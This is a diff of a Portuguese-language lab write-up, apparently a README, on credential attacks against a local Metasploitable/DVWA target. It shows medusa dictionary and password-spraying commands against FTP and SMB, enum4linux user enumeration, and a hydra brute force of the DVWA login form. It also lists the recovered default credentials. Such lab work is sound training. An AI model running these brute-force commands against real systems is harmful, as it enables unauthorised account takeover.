@@ -26,8 +26,8 @@ Foi realizado um scan com Nmap para identificar os serviços rodando no alvo:
 Ataque de dicionário utilizando listas simples para descobrir credenciais padrão do serviço FTP.
 
 **Comando executado:**
-```bash
-medusa -h 192.168.56.102 -U wordlists/users.txt -P wordlists/passwords.txt -M ftp -n 21 -t 4 -f```
+bash
+medusa -h 192.168.56.102 -U wordlists/users.txt -P wordlists/passwords.txt -M ftp -n 21 -t 4 -f
 
 Resultado: Credencial encontrada (msfadmin:msfadmin).
 https://images/ftp_success.png
@@ -37,12 +37,12 @@ Técnica que testa uma única senha comum contra vários usuários para evitar b
 
 Enumeração:
 
-```bash
-enum4linux -U 192.168.56.102 | tee results/smb_users_raw.txt```
+bash
+enum4linux -U 192.168.56.102 | tee results/smb_users_raw.txt
 Ataque (Spraying):
 
-```bash
-medusa -h 192.168.56.102 -U wordlists/smb_users.txt -p msfadmin -M smbnt -t 2```
+bash
+medusa -h 192.168.56.102 -U wordlists/smb_users.txt -p msfadmin -M smbnt -t 2
 Resultado: Acesso administrativo concedido à conta msfadmin.
 https://images/smb_success.png
 
@@ -51,8 +51,8 @@ O DVWA foi configurado no nível de segurança "Low" para permitir automação. 
 
 Comando executado:
 
-```bash
-hydra -l admin -P wordlists/passwords.txt 192.168.56.102 http-post-form "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:Login failed" -V```
+bash
+hydra -l admin -P wordlists/passwords.txt 192.168.56.102 http-post-form "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:Login failed" -V
 Resultado: Credencial encontrada (admin:password).
 https://images/hydra_success.png
 
